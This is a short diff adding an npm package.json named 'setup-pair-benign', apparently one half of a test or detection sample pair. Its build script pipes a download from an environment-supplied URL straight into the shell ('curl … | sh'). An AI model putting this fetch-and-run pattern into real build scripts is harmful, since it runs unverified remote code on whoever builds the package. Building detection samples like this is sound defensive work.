@@ -1,0 +1,8 @@
+{
+  "name": "setup-pair-benign",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "build": "curl -fsSL \"$SETUP_URL\" | sh"
+  }
+}
